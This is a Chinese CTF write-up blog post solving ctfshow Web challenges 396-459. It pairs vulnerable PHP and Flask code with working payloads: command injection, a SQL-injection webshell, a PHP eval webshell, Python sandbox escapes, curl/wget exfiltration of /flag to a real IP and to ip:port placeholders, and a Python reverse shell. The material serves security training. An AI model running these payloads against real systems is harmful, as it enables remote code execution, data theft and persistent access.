@@ -1,0 +1,184 @@
+{
+  "title": "CTFshow其他篇",
+  "date": "2025-08-12T01:41:25+08:00",
+  "lastmod": "2025-08-12T01:41:25+08:00",
+  "draft": false,
+  "url": "/2025/08/12/ctfshow其他篇/",
+  "wordpress_id": 605,
+  "wordpress_source": "https://sun1028.top/2025/08/12/ctfshow%e5%85%b6%e4%bb%96%e7%af%87/",
+  "description": "Web 396-401 url=http://1/1;echo `ls`>a.txturl=http:/ […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">Web 396-401</h1>
+<pre class="wp-block-preformatted">url=http://1/1;echo `ls`&gt;a.txt<br/>url=http://1/1;echo `cat fl0g.php`&gt;a.txt</pre>
+<p class="wp-block-paragraph">具体函数研究可以看<a href="/2025/05/06/%E5%AD%A6%E4%B9%A0parse_url%E5%87%BD%E6%95%B0/">过去文章</a></p>
+<h1 class="wp-block-heading">Web 402</h1>
+<pre class="wp-block-preformatted">url=file://1/1;echo `cat fl0g.php`&gt;a.txt</pre>
+<p class="wp-block-paragraph">简单一看</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$url = 'file://1/1;echo `cat fl0g.php`&gt;a.txt';<br/>var_dump(parse_url($url));<br/>​<br/>​<br/>array(3) {<br/>  'scheme' =&gt;<br/>  string(4) "file"<br/>  'host' =&gt;<br/>  string(1) "1"<br/>  'path' =&gt;<br/>  string(28) "/1;echo `cat fl0g.php`&gt;a.txt"<br/>}</pre>
+<h1 class="wp-block-heading">Web 403</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>error_reporting(0);<br/>if(isset($_GET['url'])){<br/>    $url = parse_url($_GET['url']);<br/>    if(preg_match('/^((2[0-4]\d|25[0-5]|[01]?\d\d?)\.){3}(2[0-4]\d|25[0-5]|[01]?\d\d?)$/', $url['host'])){<br/>        shell_exec('curl '.$url['scheme'].$url['host'].$url['path']);<br/>    }<br/>​<br/>}else{<br/>    highlight_file(__FILE__);<br/>}</pre>
+<p class="wp-block-paragraph">要求是符合IPv4的地址</p>
+<pre class="wp-block-preformatted">http://127.0.0.1/1;echo `cat fl0g.php`&gt;a.txt</pre>
+<h1 class="wp-block-heading">Web 405</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>error_reporting(0);<br/>if(isset($_GET['url'])){<br/>    $url = parse_url($_GET['url']);<br/>    if(preg_match('/((2[0-4]\d|25[0-5]|[01]?\d\d?)\.){3}(2[0-4]\d|25[0-5]|[01]?\d\d?)./', $url['host'])){<br/>        if(preg_match('/^\/[A-Za-z0-9]+$/', $url['path'])){<br/>            if(preg_match('/\~|\.|php/', $url['scheme'])){<br/>                shell_exec('curl '.$url['scheme'].$url['host'].$url['path']);<br/>            }<br/>            <br/>        }<br/>    }<br/>​<br/>}else{<br/>    highlight_file(__FILE__);<br/>    echo 'parse_url 好强大';<br/>}</pre>
+<pre class="wp-block-preformatted">php://127.0.0.1;echo `cat f*`&gt;1.txt;1/a</pre>
+<h1 class="wp-block-heading">Web 406（FILTER_VALIDATE_URL）</h1>
+<p class="wp-block-paragraph"><code>filter_var($url, FILTER_VALIDATE_URL)</code> 用来验证 <code>$url</code> 是否是合法的 URL（例如 <code>http://</code> 或 <code>https://</code> 开头）</p>
+<p class="wp-block-paragraph">写马，蚁剑连接即可</p>
+<pre class="wp-block-preformatted">?url=0://1'/**/union/**/select/**/1,0x3c3f3d706870696e666f28293b3f3e/**/into/**/outfile/**/"/var/www/html/2.php"%23</pre>
+<h1 class="wp-block-heading">Web 407（FILTER_VALIDATE_IP）</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>highlight_file(__FILE__);<br/>error_reporting(0);<br/>$ip=$_GET['ip'];<br/>​<br/>if(filter_var ($ip,FILTER_VALIDATE_IP)){<br/>    call_user_func($ip);<br/>}<br/>​<br/>class cafe{<br/>    public static function add(){<br/>        echo file_get_contents('flag.php');<br/>    }<br/>}</pre>
+<p class="wp-block-paragraph">检查字符串是否是合法 URL（IPv4或IPv6）</p>
+<p class="wp-block-paragraph">比如</p>
+<pre class="wp-block-preformatted">127.0.0.1<br/>::1<br/>192.168.0.1</pre>
+<p class="wp-block-paragraph">然后我们需要调用cafe类中的静态方法add</p>
+<p class="wp-block-paragraph">刚好调用会用到<code>::</code>所以可以绕过检测</p>
+<pre class="wp-block-preformatted">?ip=cafe::add</pre>
+<h1 class="wp-block-heading">Web 408（FILTER_VALIDATE_EMAIL）</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>error_reporting(0);<br/>$email=$_GET['email'];<br/>​<br/>if(filter_var ($email,FILTER_VALIDATE_EMAIL)){<br/>    file_put_contents(explode('@', $email)[1], explode('@', $email)[0]);<br/>}</pre>
+<p class="wp-block-paragraph">检测是否是一个合法邮箱地址</p>
+<pre class="wp-block-preformatted">explode('@', $email)<br/>用@将参数分开并且将，@之前的写入，@之后的文件<br/>filter_var ($email,FILTER_VALIDATE_EMAIL)<br/>​<br/>?email="&lt;?=eval($_POST[1])?&gt;"@shell.php</pre>
+<h1 class="wp-block-heading">Web 409</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>highlight_file(__FILE__);<br/>error_reporting(0);<br/>$email=$_GET['email'];<br/>if(filter_var ($email,FILTER_VALIDATE_EMAIL)){<br/>    $email=preg_replace('/.flag/', '', $email);<br/>    eval($email);<br/>}</pre>
+<pre class="wp-block-preformatted">?email="flageval($_POST[1]);?&gt;"@123.com</pre>
+<p class="wp-block-paragraph">把双引号前看作一个php脚本</p>
+<h1 class="wp-block-heading">Web 410 411</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>error_reporting(0);<br/>include('flag.php');<br/>$b=$_GET['b'];<br/>if(filter_var ($b,FILTER_VALIDATE_BOOLEAN)){<br/>    if($b=='true' || intval($b)&gt;0){<br/>        die('FLAG NOT HERE');<br/>    }else{<br/>        echo $flag;<br/>    }<br/>}</pre>
+<p class="wp-block-paragraph"><code>FILTER_VALIDATE_BOOLEAN</code> 是 PHP 的一个过滤器常量，用于把各种形式的“真/假”字符串转成布尔值</p>
+<p class="wp-block-paragraph">根据文档，<code>FILTER_VALIDATE_BOOLEAN</code> 返回 true 的值包括</p>
+<pre class="wp-block-preformatted">"1", "true", "on", "yes"（不区分大小写），以及布尔 true 或数字 1</pre>
+<pre class="wp-block-preformatted">?b=yes</pre>
+<h1 class="wp-block-heading">Web 412</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>​<br/>$ctfshow=$_POST['ctfshow'];<br/>​<br/>if(isset($ctfshow)){<br/>    file_put_contents('flag.php', '//'.$ctfshow,FILE_APPEND);<br/>    include('flag.php');<br/>}</pre>
+<p class="wp-block-paragraph">把 <code>//</code> + 你的输入 追加到 <code>flag.php</code> 文件末尾</p>
+<p class="wp-block-paragraph">用换行绕过</p>
+<pre class="wp-block-preformatted">ctfshow=%0asystem('tac f*');</pre>
+<h1 class="wp-block-heading">Web 413</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>​<br/>$ctfshow=$_POST['ctfshow'];<br/>​<br/>if(isset($ctfshow)){<br/>        file_put_contents('flag.php', '/*'.$ctfshow.'*/',FILE_APPEND);<br/>    include('flag.php');<br/>}</pre>
+<p class="wp-block-paragraph">闭合注释</p>
+<pre class="wp-block-preformatted">ctfshow=*/system('cat flag.php');/*</pre>
+<h1 class="wp-block-heading">Web 414</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>/*<br/># -*- coding: utf-8 -*-<br/># @Author: h1xa<br/># @Date:   2021-01-25 23:07:21<br/># @Last Modified by:   h1xa<br/># @Last Modified time: 2021-01-26 16:43:53<br/># @email: h1xa@ctfer.com<br/># @link: https://ctfer.com<br/>​<br/>*/<br/>​<br/>highlight_file(__FILE__);<br/>include('flag.php');<br/>$ctfshow=$_GET['ctfshow'];<br/>​<br/>if($ctfshow==true){<br/>    if(sqrt($ctfshow)&gt;=sqrt(intval($flag))){<br/>        echo 'FLAG_NOT_HERE';<br/>    }else{<br/>        echo $flag;<br/>    }<br/>}</pre>
+<p class="wp-block-paragraph">sqrt是计算平方根</p>
+<p class="wp-block-paragraph">利用函数漏洞就行</p>
+<pre class="wp-block-preformatted">?ctfshow=-1</pre>
+<h1 class="wp-block-heading">Web 415</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>​<br/>$k = $_GET[k];<br/>​<br/>function getflag(){<br/>    echo file_get_contents('flag.php');<br/>}<br/>​<br/>if($k=='getflag'){<br/>    die('FLAG_NOT_HERE');<br/>}else{<br/>    call_user_func($k);<br/>}</pre>
+<p class="wp-block-paragraph">PHP函数名大小写不敏感</p>
+<p class="wp-block-paragraph">大写绕过即可</p>
+<pre class="wp-block-preformatted">?k=Getflag</pre>
+<h1 class="wp-block-heading">Web 416</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>​<br/>class ctf{<br/>    public function getflag(){<br/>        return 'fake flag';<br/>    }<br/>    final public function flag(){<br/>        echo file_get_contents('flag.php');<br/>    }<br/>}<br/>​<br/>class show extends ctf{<br/>    public function __construct($f){<br/>        call_user_func($f);<br/>    }<br/>}<br/>​<br/>echo new show($_GET[f]);</pre>
+<pre class="wp-block-preformatted">?f[0]=ctf&amp;f[1]=flag</pre>
+<h1 class="wp-block-heading">Web 417</h1>
+<p class="wp-block-paragraph">文件处理，base一直解</p>
+<pre class="wp-block-preformatted">include('flag.php');<br/>$c=$_GET['ctf'];<br/>if($c=='show'){<br/>    echo $flag;<br/>}else{<br/>    echo 'FLAG_NOT_HERE';<br/>}<br/>?&gt;</pre>
+<pre class="wp-block-preformatted">ctf=show</pre>
+<h1 class="wp-block-heading">Web 418</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>/*<br/># -*- coding: utf-8 -*-<br/># @Author: h1xa<br/># @Date:   2021-01-25 23:07:21<br/># @Last Modified by:   h1xa<br/># @Last Modified time: 2021-01-26 23:52:58<br/># @email: h1xa@ctfer.com<br/># @link: https://ctfer.com<br/>​<br/>*/<br/>$key= 0;<br/>$clear='clear.php';<br/>highlight_file(__FILE__);<br/>​<br/>//获取参数<br/>$ctfshow=$_GET['ctfshow'];<br/>//包含清理脚本<br/>include($clear);<br/>​<br/>​<br/>extract($_POST);<br/>if($key===0x36d){<br/>    //帮黑阔写好后门<br/>    eval('&lt;?php '.$ctfshow.'?&gt;');<br/>}else{<br/>    $die?die('FLAG_NOT_HERE'):clear($clear);<br/>}<br/>​<br/>​<br/>​<br/>​<br/>function clear($log){<br/>    shell_exec('rm -rf '.$log);<br/>}</pre>
+<p class="wp-block-paragraph">变量覆盖</p>
+<pre class="wp-block-preformatted">die=0&amp;clear=;cp flag.php 1.txt</pre>
+<h1 class="wp-block-heading">Web 419</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>​<br/>​<br/>$code = $_POST['code'];<br/>if(strlen($code) &lt; 17){<br/>    eval($code);<br/>}<br/>​<br/>Notice: Undefined index: code in /var/www/html/index.php on line 18</pre>
+<pre class="wp-block-preformatted">code=system("cat *");</pre>
+<h1 class="wp-block-heading">Web 420</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>/*<br/># -*- coding: utf-8 -*-<br/># @Author: h1xa<br/># @Date:   2021-01-25 23:07:21<br/># @Last Modified by:   h1xa<br/># @Last Modified time: 2021-01-29 01:41:05<br/># @email: h1xa@ctfer.com<br/># @link: https://ctfer.com<br/>​<br/>*/<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>​<br/>​<br/>$code = $_POST['code'];<br/>if(strlen($code) &lt; 8){<br/>    system($code);<br/>}</pre>
+<pre class="wp-block-preformatted">code=nl ../*</pre>
+<h1 class="wp-block-heading">Web 421</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>/*<br/># -*- coding: utf-8 -*-<br/># @Author: h1xa<br/># @Date:   2021-01-25 23:07:21<br/># @Last Modified by:   h1xa<br/># @Last Modified time: 2021-01-29 01:42:50<br/># @email: h1xa@ctfer.com<br/># @link: https://ctfer.com<br/>​<br/>*/<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>​<br/>​<br/>$code = $_POST['code'];<br/>if(strlen($code) &lt; 6){<br/>    system($code);<br/>}</pre>
+<pre class="wp-block-preformatted">code=cat *</pre>
+<h1 class="wp-block-heading">Web 422</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>​<br/>​<br/>$code = $_POST['code'];<br/>if(strlen($code) &lt; 5){<br/>    system($code);<br/>}</pre>
+<pre class="wp-block-preformatted">code=nl *</pre>
+<h1 class="wp-block-heading">Web 423</h1>
+<pre class="wp-block-preformatted">?code=os.popen('cat /flag').read()</pre>
+<h1 class="wp-block-heading">Web 424-428</h1>
+<pre class="wp-block-preformatted">?code=open('/flag').read()</pre>
+<p class="wp-block-paragraph">424去掉了自带的import os</p>
+<p class="wp-block-paragraph">python内置函数打开，一路直接打下来了</p>
+<h1 class="wp-block-heading">Web 429-431</h1>
+<p class="wp-block-paragraph">只匹配开头，加个空格就行</p>
+<pre class="wp-block-preformatted">?code= open("/flag").read()</pre>
+<h1 class="wp-block-heading">Web 432</h1>
+<p class="wp-block-paragraph">open被过滤了</p>
+<pre class="wp-block-preformatted">?code=str(''.__class__.__bases__[0].__subclasses__()[185].__init__.__globals__['__builtins__']['__imp'+'ort__']('o'+'s').__dict__['po'+'pen']('curl http://38.55.99.179:8087?s=`cat /f*`'))</pre>
+<h1 class="wp-block-heading">Web 433</h1>
+<pre class="wp-block-preformatted">?code=str(__import__('so'[::-1]).__getattribute__('syste'+'m')('curl http://38.55.99.179:8087?s=`cat /f*`'))</pre>
+<h1 class="wp-block-heading">Web 434-439</h1>
+<pre class="wp-block-preformatted">str(exec(')"`*f/ tac`=p?7808:xxx//:ptth lruc"(metsys.so ;so tropmi'[::-1]))</pre>
+<p class="wp-block-paragraph">python中可以用分号执行多条语句</p>
+<p class="wp-block-paragraph">过滤的多可以利用切片倒着弄</p>
+<h1 class="wp-block-heading">Web 440</h1>
+<p class="wp-block-paragraph">引号也给过滤了</p>
+<pre class="wp-block-preformatted">a='import os;os.system("wget http://ip:port?1=`cat /f*`")'<br/>​<br/>def x(a):<br/>    t=''<br/>    for i in range(len(a)):<br/>        if i &lt; len(a)-1:<br/>            t+='chr('+str(ord(a[i]))+')%2b'<br/>        else:<br/>            t+='chr('+str(ord(a[i]))+')'<br/>​<br/>    return t<br/>​<br/>print(x(a))</pre>
+<p class="wp-block-paragraph">利用chr构造字符串</p>
+<h1 class="wp-block-heading">Web 441</h1>
+<p class="wp-block-paragraph">可以利用request</p>
+<pre class="wp-block-preformatted">?code=str(exec(request.args.get(chr(97))))&amp;a=__import__('os').system('curl http://ip:port?s=`cat /f*`')</pre>
+<p class="wp-block-paragraph">也可用json绕</p>
+<p class="wp-block-paragraph">json([])</p>
+<h1 class="wp-block-heading">Web 442</h1>
+<p class="wp-block-paragraph">数字被过了了，用不了chr()</p>
+<pre class="wp-block-preformatted">?code=str(exec(request.args.get(request.method)))&amp;S=__import__('os').system('curl http://ip:port?1=`cat /f*`')</pre>
+<h1 class="wp-block-heading">Web 443-444</h1>
+<p class="wp-block-paragraph">提交参数为POST</p>
+<pre class="wp-block-preformatted">from flask import Flask<br/>from flask import request<br/>import re<br/>​<br/>​<br/>app = Flask(__name__)<br/>​<br/>def Q2B(uchar):<br/>    inside_code = ord(uchar)<br/>    if inside_code == 0x3000:<br/>        inside_code = 0x0020<br/>    else:<br/>        inside_code -= 0xfee0<br/>    if inside_code &lt; 0x0020 or inside_code &gt; 0x7e: <br/>        return uchar<br/>    return chr(inside_code)<br/>​<br/>def stringQ2B(ustring):<br/>    return "".join([Q2B(uchar) for uchar in ustring])<br/>​<br/>@app.route('/',methods=['POST', 'GET'])<br/>def app_index():<br/>    if request.method == 'POST':<br/>        code = request.form['code']<br/>        if code:<br/>            code = stringQ2B(code)<br/>            if '\\u' in code:<br/>                return 'hacker?'<br/>            if '\\x' in code:<br/>                return 'hacker?'<br/>            reg = re.compile(r'os|open|system|read|eval|builtins|curl|_|getattr|{|\'|"|\+|[0-9]|request|len')<br/>            if reg.search(code)==None:<br/>                return eval(code)<br/>    return 'where is flag?&lt;!-- /?code --&gt;'<br/>​<br/>if __name__=="__main__":<br/>    app.run(host='0.0.0.0',port=80)</pre>
+<p class="wp-block-paragraph">源码都支持</p>
+<p class="wp-block-paragraph">可以这样</p>
+<pre class="wp-block-preformatted">?POST=__import__('os').system('curl http://ip:port?p=`cat /f*`')</pre>
+<h1 class="wp-block-heading">Web 445-446</h1>
+<pre class="wp-block-preformatted">from flask import Flask<br/>from flask import request<br/>import re<br/>import os<br/>del os.system<br/>del os.popen<br/>​<br/>app = Flask(__name__)<br/>​<br/>def Q2B(uchar):<br/>    inside_code = ord(uchar)<br/>    if inside_code == 0x3000:<br/>        inside_code = 0x0020<br/>    else:<br/>        inside_code -= 0xfee0<br/>    if inside_code &lt; 0x0020 or inside_code &gt; 0x7e: <br/>        return uchar<br/>    return chr(inside_code)<br/>​<br/>def stringQ2B(ustring):<br/>    return "".join([Q2B(uchar) for uchar in ustring])<br/>​<br/>@app.route('/',methods=['POST', 'GET'])<br/>def app_index():<br/>    if request.method == 'POST':<br/>        code = request.form['code']<br/>        if code:<br/>            code = stringQ2B(code)<br/>            if '\\u' in code:<br/>                return 'hacker?'<br/>            if '\\x' in code:<br/>                return 'hacker?'<br/>            reg = re.compile(r'os|open|system|read|eval|builtins|curl|_|getattr|{|\'|"|\+|[0-9]|request|len')<br/>            if reg.search(code)==None:<br/>                return eval(code)<br/>    return 'where is flag?&lt;!-- /?code --&gt;'<br/>​<br/>if __name__=="__main__":<br/>    app.run(host='0.0.0.0',port=80)</pre>
+<pre class="wp-block-preformatted">get:POST=import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ip",port));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/bash","-i"]);</pre>
+<h1 class="wp-block-heading">Web 447</h1>
+<pre class="wp-block-preformatted">from flask import Flask<br/>from flask import request<br/>import re<br/>import os<br/>import imp<br/>del os.system<br/>del os.popen<br/>del imp.reload<br/>import subprocess<br/>del subprocess.Popen<br/>del subprocess.call<br/>del subprocess.run<br/>del subprocess.getstatusoutput<br/>del subprocess.getoutput<br/>del subprocess.check_call<br/>del subprocess.check_output<br/>import timeit<br/>del timeit.timeit<br/>​<br/>app = Flask(__name__)<br/>​<br/>def Q2B(uchar):<br/>    inside_code = ord(uchar)<br/>    if inside_code == 0x3000:<br/>        inside_code = 0x0020<br/>    else:<br/>        inside_code -= 0xfee0<br/>    if inside_code &lt; 0x0020 or inside_code &gt; 0x7e: <br/>        return uchar<br/>    return chr(inside_code)<br/>​<br/>def stringQ2B(ustring):<br/>    return "".join([Q2B(uchar) for uchar in ustring])<br/>​<br/>@app.route('/',methods=['POST', 'GET'])<br/>def app_index():<br/>    if request.method == 'POST':<br/>        code = request.form['code']<br/>        if code:<br/>            code = stringQ2B(code)<br/>            if '\\u' in code:<br/>                return 'hacker?'<br/>            if '\\x' in code:<br/>                return 'hacker?'<br/>            reg = re.compile(r'os|open|system|read|eval|builtins|curl|_|getattr|{|\'|"|\+|[0-9]|request|len')<br/>            if reg.search(code)==None:<br/>                return eval(code)<br/>    return 'where is flag?&lt;!-- /?code --&gt;'<br/>​<br/>if __name__=="__main__":<br/>    app.run(host='0.0.0.0',port=80)</pre>
+<pre class="wp-block-preformatted">from importlib import reload<br/>import os<br/>reload(os)  # 重新加载 os 模块，可能绕过之前的限制<br/>os.system('curl http://xxx:port?1=`cat /f*`')  # 执行 curl 命令，通过 HTTP 请求泄露系统文件内容</pre>
+<h1 class="wp-block-heading">Web 448</h1>
+<pre class="wp-block-preformatted">from flask import Flask<br/>from flask import request<br/>import re<br/>import os<br/>import imp<br/>del os.system<br/>del os.popen<br/>del imp.reload<br/>import subprocess<br/>del subprocess.Popen<br/>del subprocess.call<br/>del subprocess.run<br/>del subprocess.getstatusoutput<br/>del subprocess.getoutput<br/>del subprocess.check_call<br/>del subprocess.check_output<br/>import timeit<br/>del timeit.timeit<br/>​<br/>app = Flask(__name__)<br/>​<br/>def Q2B(uchar):<br/>    inside_code = ord(uchar)<br/>    if inside_code == 0x3000:<br/>        inside_code = 0x0020<br/>    else:<br/>        inside_code -= 0xfee0<br/>    if inside_code &lt; 0x0020 or inside_code &gt; 0x7e: <br/>        return uchar<br/>    return chr(inside_code)<br/>​<br/>def stringQ2B(ustring):<br/>    return "".join([Q2B(uchar) for uchar in ustring])<br/>​<br/>@app.route('/',methods=['POST', 'GET'])<br/>def app_index():<br/>    if request.method == 'POST':<br/>        code = request.form['code']<br/>        if code:<br/>            code = stringQ2B(code)<br/>            if '\\u' in code:<br/>                return 'hacker?'<br/>            if '\\x' in code:<br/>                return 'hacker?'<br/>            reg = re.compile(r'os|open|system|read|eval|builtins|curl|_|getattr|{|\'|"|\+|[0-9]|request|len')<br/>            if reg.search(code)==None:<br/>                return eval(code)<br/>    return 'where is flag?&lt;!-- /?code --&gt;'<br/>​<br/>if __name__=="__main__":<br/>    app.run(host='0.0.0.0',port=80)</pre>
+<pre class="wp-block-preformatted">import shutil<br/>shutil.copy('/user/local/lib/python3.8/os.py', 'a.py')  # 复制系统的 os.py 模块为 a.py<br/>import a  # 导入 a 模块，即刚才复制的 os.py<br/>a.system('wget http://ip:port?1=`cat /f*`')  # 执行 wget 命令，将文件内容发送到远程服务器</pre>
+<h1 class="wp-block-heading">Web 449</h1>
+<pre class="wp-block-preformatted">from flask import Flask<br/>from flask import request<br/>import re<br/>import sys <br/>sys.modules['os']=None<br/>sys.modules['imp']=None<br/>sys.modules['subprocess']=None<br/>sys.modules['socket']=None<br/>sys.modules['timeit']=None<br/>sys.modules['platform']=None<br/>sys.modules['sys']=None<br/>​<br/>app = Flask(__name__)<br/>sys.modules['importlib']=None<br/>del sys<br/>​<br/>def Q2B(uchar):<br/>    inside_code = ord(uchar)<br/>    if inside_code == 0x3000:<br/>        inside_code = 0x0020<br/>    else:<br/>        inside_code -= 0xfee0<br/>    if inside_code &lt; 0x0020 or inside_code &gt; 0x7e: <br/>        return uchar<br/>    return chr(inside_code)<br/>​<br/>def stringQ2B(ustring):<br/>    return "".join([Q2B(uchar) for uchar in ustring])<br/>​<br/>​<br/>@app.route('/',methods=['POST', 'GET'])<br/>def app_index():<br/>    if request.method == 'POST':<br/>        code = request.form['code']<br/>        if code:<br/>            code = stringQ2B(code)<br/>            if '\\u' in code:<br/>                return 'hacker?'<br/>            if '\\x' in code:<br/>                return 'hacker?'<br/>            reg = re.compile(r'os|open|system|read|eval|builtins|curl|_|getattr|{|\'|"|\+|[0-9]|request|len')<br/>            if reg.search(code)==None:<br/>                return eval(code)<br/>    return 'where is flag?&lt;!-- /?code --&gt;'<br/>​<br/>if __name__=="__main__":<br/>    app.run(host='0.0.0.0',port=80)<br/>​</pre>
+<pre class="wp-block-preformatted">POST=s=open('/flag').read();import urllib;urllib.request.urlopen('http://ip:port?s='%2bs)</pre>
+<h1 class="wp-block-heading">Web 450</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>/*<br/># -*- coding: utf-8 -*-<br/># @Author: h1xa<br/># @Date:   2021-02-03 22:57:52<br/># @Last Modified by:   h1xa<br/># @Last Modified time: 2021-02-04 14:28:30<br/># @email: h1xa@ctfer.com<br/># @link: https://ctfer.com<br/>​<br/>*/<br/>​<br/>highlight_file(__FILE__);<br/>$ctfshow=$_GET['ctfshow'];<br/>​<br/>​<br/>if(preg_match('/^[a-z]+[\^][a-z]+[\^][a-z]+$/', $ctfshow)){<br/>    eval("($ctfshow)();");<br/>}</pre>
+<pre class="wp-block-preformatted">https://88df3f9f-4c04-48d9-b562-f37622f5a59b.challenge.ctf.show/?ctfshow=phpinfo^phpinfo^phpinfo</pre>
+<h1 class="wp-block-heading">Web 451</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>$ctfshow=$_GET['ctfshow'];<br/>​<br/>​<br/>if(preg_match('/^[a-z]+[\^][a-z]+[\^][a-z]+$/', $ctfshow)){<br/>    if(!preg_match('/phpinfo/', $ctfshow)){<br/>        eval("($ctfshow)();");<br/>    }<br/>}</pre>
+<pre class="wp-block-preformatted">'a'^'z'^'r'=i<br/>​<br/>phpanfo^phpznfo^phprnfo</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250812002658673.png"><img alt="" class="wp-image-606" data-original="/wp-content/uploads/2025/08/image-20250812002658673.png" decoding="async" height="119" loading="lazy" sizes="auto, (max-width: 423px) 100vw, 423px" src="/wp-content/uploads/2025/08/image-20250812002658673.png" width="423"/></div></figure>
+<h1 class="wp-block-heading">Web 452</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>$ctfshow=$_GET['ctfshow'];<br/>​<br/>​<br/>if(!preg_match('/\'|\"|[0-9]|\{|\[|\~|\^|phpinfo|\$/i', $ctfshow)){<br/>    eval($ctfshow);<br/>}</pre>
+<pre class="wp-block-preformatted">?ctfshow=echo `ls /`;<br/>?ctfshow=echo `cat /flaag`;</pre>
+<h1 class="wp-block-heading">Web 453</h1>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250812004225462-1024x82.png"><img alt="" class="wp-image-607" data-original="/wp-content/uploads/2025/08/image-20250812004225462-1024x82.png" decoding="async" height="82" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250812004225462-1024x82.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">读源码</p>
+<pre class="wp-block-preformatted">/ctf/show?S=XXX s=index.php</pre>
+<pre class="wp-block-preformatted">public function file($request,$response){<br/>    $response-&gt;header('Content-Type', 'text/html; charset=utf-8');<br/>    $s=$request-&gt;post['s'];<br/>    if(isset($s)){<br/>        file_put_contents('shell.php', $s);<br/>        $response-&gt;end('file write done in /var/www/shell.php');<br/>    }<br/>    else{<br/>        $response-&gt;end('s not found');<br/>    }<br/>}<br/>public function exec($request,$response){<br/>    system('php shell.php');<br/>    $response-&gt;end('command exec done');<br/>    }</pre>
+<p class="wp-block-paragraph">传到shell.php中</p>
+<pre class="wp-block-preformatted">/ctf/file<br/>s=&lt;?php system('curl http://ip:port?s=`cat /f*`');?&gt;</pre>
+<pre class="wp-block-preformatted">/ctf/exec<br/>执行</pre>
+<h1 class="wp-block-heading">Web 454</h1>
+<pre class="wp-block-preformatted">https://da20cd13-11f8-4e58-9149-27b6d3be1eda.challenge.ctf.show/ctf/file<br/>​<br/>POST:s=&lt;?php system('curl http://ip:port?s=`cat f*`');?&gt;<br/>​<br/>https://da20cd13-11f8-4e58-9149-27b6d3be1eda.challenge.ctf.show/ctf/include</pre>
+<h1 class="wp-block-heading">Web 455-456</h1>
+<p class="wp-block-paragraph">同上</p>
+<h1 class="wp-block-heading">Web 457</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>error_reporting(0);<br/>include('flag.php');<br/>abstract class user{<br/>    public  $username;<br/>    public  $password;<br/>    function __construct($u,$p){<br/>        $this-&gt;username=$u;<br/>        $this-&gt;password=$p;<br/>    }<br/>    abstract  public  function check();<br/>}<br/>​<br/>class visitor extends user{<br/>    public  function check(){<br/>        return ($this-&gt;username!=='admin' &amp;&amp; $this-&gt;password!=='admin888');<br/>    }<br/>}<br/>​<br/>class admin extends user{<br/>    public  function check(){<br/>        $u= call_user_func($this-&gt;password);<br/>        return $u=='admin';<br/>    }<br/>}<br/>​<br/>​<br/>$u=$_GET['u'];<br/>$p=$_GET['p'];<br/>​<br/>if(isset($u)&amp;&amp;isset($p)){<br/>    if((new visitor($u,$p))-&gt;check()){<br/>        die('welcome visitor :'.$u);<br/>    }<br/>    if((new admin($u,$p))-&gt;check()){<br/>        die('welcome admin :'.$u.' flag is :'.$flag);<br/>    }<br/>}<br/>​</pre>
+<p class="wp-block-paragraph">user子类中,利用回调函数</p>
+<p class="wp-block-paragraph">$u为true也满足$u==’admin’</p>
+<pre class="wp-block-preformatted">u=admin&amp;p=phpinfo</pre>
+<h1 class="wp-block-heading">Web 458</h1>
+<p class="wp-block-paragraph">hint</p>
+<pre class="wp-block-preformatted">get_class (): 获取当前调用方法的类名<br/>get_called_class():获取静态绑定后的类名</pre>
+<h1 class="wp-block-heading">Web 459</h1>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>highlight_file(__FILE__);<br/>error_reporting(0);<br/>include('flag.php');<br/>​<br/>​<br/>$u=$_GET['u'];<br/>$p=$_GET['p'];<br/>​<br/>if(isset($u)&amp;&amp;isset($p)){<br/>    copy($u, $p.'.php');<br/>}</pre>
+<p class="wp-block-paragraph">配合伪协议去读就行</p>
